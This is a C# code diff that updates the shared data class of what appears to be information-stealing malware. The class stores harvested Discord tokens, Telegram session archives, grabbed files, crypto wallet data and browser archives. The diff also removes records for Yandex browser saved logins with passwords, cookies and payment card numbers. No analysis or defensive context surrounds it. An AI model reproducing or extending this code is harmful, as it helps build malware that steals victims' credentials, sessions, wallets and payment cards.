@@ -4,35 +4,14 @@
     {
         public static List<string> DiscordTokens { get; set; } = [];
         public static List<string> DiscordErrors { get; set; } = [];
-        public static string TelegramSession { get; set; } = string.Empty;
+        public static byte[] TelegramSessionArchive { get; set; } = [];
         public static List<string> TelegramErrors { get; set; } = [];
-        public static string GrabbedFiles { get; set; } = string.Empty;
+        public static byte[] GrabbedFilesArchive { get; set; } = [];
         public static int GrabbedFilesCount { get; set; }
         public static List<string> GrabbedFilesErrors { get; set; } = [];
-        public static string GrabbedExodus { get; set; } = string.Empty;
-        public static Dictionary<string, string> CryptoWallets { get; set; } = [];
+        public static Dictionary<string, byte[]> CryptoWallets { get; set; } = [];
         public static Dictionary<string, string> WalletsErrors { get; set; } = [];
+        public static byte[] GrabbedBrowsersArchive { get; set; } = [];
+        public static string BrowserError { get; set; } = string.Empty;
     }
-
-    public record YandexLoginData(
-        string Url,
-        string Username,
-        string? Password,
-        DateTime? Created = null
-    );
-
-    public record YandexCookies(
-        string Domain,
-        string Name,
-        string Value,
-        string Path,
-        DateTime? Expires = null
-    );
-
-    public record YandexCards(
-        string NameOnCard,
-        string CardNumber,
-        string ExpirationMonth,
-        string ExpirationYear
-    );
 }
